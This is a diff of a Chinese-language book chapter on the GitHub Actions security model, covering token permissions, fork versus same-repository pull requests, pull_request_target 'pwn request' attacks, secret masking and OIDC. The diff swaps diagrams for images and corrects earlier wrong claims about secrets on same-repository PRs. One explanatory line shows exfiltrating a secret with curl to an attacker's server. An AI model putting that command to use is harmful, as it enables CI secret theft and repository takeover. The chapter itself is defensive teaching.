@@ -1,4 +1,4 @@
-# 篇 10　安全与信任模型
+# 篇　10　安全与信任模型
 
 **本章核心问题**：**同样是 Pull Request，为什么自己人开的 PR 能拿到 secrets 和写权限，外部 fork 开的就只有只读、什么 secret 都拿不到？**
 
@@ -43,16 +43,9 @@ OIDC（OpenID Connect）是一种身份联合机制。它让 workflow 用一个�
 
 ### 10.1.5 概念关系图
 
-```mermaid
-flowchart TB
-    PR[Pull Request] --> Q{代码来源可信?}
-    Q -->|同仓分支<br/>提议者有写权限| TRUST[可信<br/>给 secrets + 写 token]
-    Q -->|外部 fork| UNTRUST[不可信<br/>只读 token + 无 secrets]
-    DEF[默认分支 workflow 定义] -.信任锚点.-> PERM[决定权限与 secret]
-    PRT[pull_request_target] -.读默认分支定义<br/>但若 checkout PR 代码则危险.-> DANGER[pwn request 风险]
-```
+![图 10-1](pic/ch10-security/fig-01.png)
 
-读图指引：整张图就一根判断轴——代码来源可不可信。同仓分支可信，给 secrets 和写权限；外部 fork 不可信，只读、无 secret。`pull_request_target` 是条特例通道：它读可信的默认分支定义、却给 fork 写权限，一旦有人在它里面 checkout 了 PR 代码，可信与不可信就混了，这就是右下角的 pwn request 风险（10.4 详解）。
+读图指引：整张图就一根判断轴——代码来源可不可信。同仓分支可信，给 secrets 和写权限；外部 fork 不可信，只读、无 secret。`pull_request_target` 是条特例通道：它读可信的默认分支定义、却给 fork 写权限，一旦有人在它里面 checkout 了 PR 代码，可信与不可信就混了，这就是右下角的 pwn request 风险。
 
 ## 10.2 GITHUB_TOKEN 与 permissions
 
@@ -73,22 +66,14 @@ permissions:
 
 ### 二、运行机制
 
-GITHUB_TOKEN 在每个 job 启动时由平台铸造，job 结束失效。它对一组 API 端点有写权限——但有一个绝对例外：**来自 fork 的 PR，token 永远只读**，无论 permissions 怎么写都改不了这一点。
+GITHUB_TOKEN 在每个 job 启动时由平台铸造，job 结束失效。它对一组 API 端点有写权限——但有一个关键例外：**来自 fork 的 PR 经 `pull_request` 事件触发时，token 强制只读**，无论 permissions 怎么写都改不了。（唯一让 fork PR 拿到写 token 的途径是 `pull_request_target`，这正是它高危的根源，见 10.4。）
 
 `permissions` 的两个关键行为：
 
 - **整组替换，不是逐键合并**：一旦声明 permissions，未列出的权限全部变成 `none`。写一项 `contents: read`，其余权限（issues、pull-requests 等）一律归零。这点篇 5 的 5.7 已详述，是最小权限的强制手段。
-- **fork PR 强制只读**：公开 fork 的 PR，token 始终只读，permissions 写了 write 也无效。这是平台级硬规则。
+- **fork PR 经 `pull_request` 触发时强制只读**：公开 fork 的 PR 走 `pull_request` 事件时 token 始终只读，permissions 写 write 也无效。例外是 `pull_request_target`——它给 fork PR 写 token 与 secrets（10.4 详述其风险）。
 
-```mermaid
-flowchart TD
-    JOB[job 启动] --> MINT[平台铸造 GITHUB_TOKEN]
-    MINT --> SRC{PR 来自 fork?}
-    SRC -->|是| RO[强制只读<br/>permissions 写 write 也无效]
-    SRC -->|否| PERMK{有 permissions 声明?}
-    PERMK -->|有| REPLACE[整组替换：<br/>列出的按声明，未列出的 none]
-    PERMK -->|无| DEFAULT[用仓库/组织默认权限]
-```
+![图 10-2](pic/ch10-security/fig-02.png)
 
 ### 三、设计原因
 
@@ -110,20 +95,13 @@ token 一 job 一铸、用完即失效，是最小化泄露窗口——就算泄
 | 同仓分支（提议者有写权限）| 可写（按 permissions） | 能 | 提议者已对仓库有写权限，共享 secret 是安全的 |
 | 外部 fork（pull_request 事件）| 强制只读 | 不能（secrets 为空） | 不可信代码，给只读无密，最强保护 |
 | 外部 fork（pull_request_target 事件）| 可写 | 能 | 危险——见 10.4，这是高危通道 |
-| Dependabot 发起的 PR | 按专门规则（默认受限）| 走 Dependabot secrets | 虽是本仓分支，但按不可信处理 |
+| Dependabot 发起的 PR | 默认只读（与 fork PR 同档） | 不能用普通 Actions secrets；只能用 Dependabot secrets | 虽来自本仓分支，但依赖更新内容不完全可控，按不可信处理；密钥走独立通道 |
 
-```mermaid
-flowchart TD
-    PR[PR 触发] --> SRC{来源}
-    SRC -->|同仓分支| SAME["token 可写 + 有 secrets<br/>（提议者本有写权限）"]
-    SRC -->|fork + pull_request| FORK["token 只读 + 无 secrets<br/>（最强保护）"]
-    SRC -->|fork + pull_request_target| PRT["token 可写 + 有 secrets<br/>高危，见 10.4"]
-    SRC -->|Dependabot| DEP["受限 + Dependabot 专用 secrets"]
-```
+![图 10-3](pic/ch10-security/fig-03.png)
 
 关键认知：**判据是"提议代码的人可不可信"，不是"是不是 PR"**。同仓分支 PR 的提议者已经有仓库写权限，再给他 secrets 不增加风险——他本来就能直接 push。fork PR 的提议者是陌生人，给只读无密是唯一安全的默认。
 
-有一个反直觉点：即使是同仓两个分支之间的 PR（dev → main），用 `pull_request` 事件触发时**也读不到 secrets**——这一限制对所有 pull_request 一视同仁。要在 PR 上用 secrets（如发布预览），需要换思路（如 pull_request_target 谨慎使用，或 workflow_run 接力）。
+必须把范围划准：**"不注入 secrets、token 强制只读"只针对来自 fork 的 pull_request**。同仓两个分支之间的 PR（dev → main）触发 `pull_request` 时，secrets 正常可读、token 按 permissions 决断——因为提议者本就持有仓库写权限，上表第一行说的就是这种情况。需要在 fork PR 上用 secrets（如发布预览）才需要换思路：workflow_run 接力，或谨慎使用 pull_request_target。
 
 ### 设计原因
 
@@ -162,17 +140,7 @@ jobs:
 
 这就是 **pwn request**：攻击者开一个 fork PR，往代码里塞恶意逻辑（如在 build 脚本里加 `curl 攻击者服务器 -d $SECRET`），workflow 用 pull_request_target 拿着 secrets 和写 token 把这段代码跑了——secret 被外发，仓库被接管。
 
-```mermaid
-sequenceDiagram
-    participant ATK as 攻击者（fork PR）
-    participant GH as GitHub
-    participant WF as pull_request_target workflow
-    ATK->>GH: 开 fork PR，build 脚本里藏恶意代码
-    GH->>WF: 触发 pull_request_target（带 secrets + 写 token）
-    WF->>WF: checkout PR head（拉了恶意代码）
-    WF->>WF: npm build 执行了恶意代码
-    WF->>ATK: secret 被外发 / 仓库被改写
-```
+![图 10-4](pic/ch10-security/fig-04.png)
 
 防御：用 pull_request_target 时**绝不 checkout PR 代码**；需要构建不可信代码又要写权限，用"pull_request 无密构建 + workflow_run 接力带密处理"的两段式（详见篇 4）。
 
@@ -222,18 +190,7 @@ masking 的定位是"防手滑"，不是"防恶意"。它能挡住"不小心 ech
 
 ### 一、运行机制
 
-```mermaid
-sequenceDiagram
-    participant WF as workflow
-    participant GH as GitHub OIDC Provider
-    participant Cloud as 云厂商（AWS 等）
-    WF->>GH: 请求 OIDC 身份令牌（带 job 身份声明）
-    GH->>WF: 签发短期 JWT
-    WF->>Cloud: 用 JWT 换临时凭据
-    Cloud->>Cloud: 校验 JWT 来源（仓库/分支/环境）
-    Cloud->>WF: 颁发短期访问凭据
-    WF->>Cloud: 用临时凭据操作资源
-```
+![图 10-5](pic/ch10-security/fig-05.png)
 
 workflow 向 GitHub 要一个短期身份令牌，拿去云厂商换临时凭据。云端按令牌里的声明（哪个仓库、哪个分支、哪个 environment）做条件信任——只信任指定来源。需要 `permissions: id-token: write`。
 
@@ -269,7 +226,7 @@ secret 可配在三个层级：组织、仓库、environment。优先级 environ
 
 - 安全模型的主线：用可信的 workflow 定义（base/默认分支）作信任锚点，绝不让不可信代码借触发获得权限。
 - GITHUB_TOKEN 一 job 一铸、用完即失效；permissions 整组替换（写一项其余归 none）；fork PR 的 token 强制只读，permissions 改不了。
-- 能不能拿 secrets/写权限，判据是"代码来源可不可信"：同仓分支可信（有 secrets+写），外部 fork 不可信（只读无密），Dependabot 按不可信处理。pull_request 一律读不到 secrets，连同仓分支也不行。
+- 能不能拿 secrets/写权限，判据是"代码来源可不可信"：同仓分支可信（有 secrets+写），外部 fork 不可信（只读无密），Dependabot 按不可信处理。"无密只读"的限制只作用于 fork 来源的 pull_request，同仓分支 PR 不受影响。
 - pull_request_target 给 fork PR 权限和 secrets，安全前提是不 checkout PR 代码；打破前提（显式 checkout PR head）就是 pwn request，可致 secret 外泄、仓库接管。2025-12-8 起其定义锚定默认分支。
 - secret masking 只防手滑式明文泄露，不防 base64/反转/外发——不是安全边界。
 - OIDC 用短期凭据换掉长期云密钥，是云访问推荐方式。
@@ -281,7 +238,7 @@ secret 可配在三个层级：组织、仓库、environment。优先级 environ
 答：fork PR 的 token 平台级强制只读，permissions 改不了；而且执行权限以可信的 workflow 定义为准，PR 改 yaml 无效。详见 10.2、10.4。
 
 **问题 2**：为什么我的 PR 读不到 secrets？
-答：pull_request 事件一律读不到 secrets——连同仓两个分支之间的 PR 也不行。需要 secrets 的 PR 自动化换 pull_request_target（谨慎）或 workflow_run 接力。详见 10.3。
+答：先确认 PR 来源。来自 fork 的 pull_request 不注入 secrets 且 token 只读——这是平台硬规则；同仓分支 PR 则正常可读。fork PR 需要 secrets 的自动化，用 workflow_run 接力或谨慎使用 pull_request_target。详见 10.3。
 
 **问题 3**：pull_request_target 安全吗？
 答：本身安全，前提是不 checkout PR 代码。一旦显式 checkout PR head，就是 pwn request 漏洞。详见 10.4。
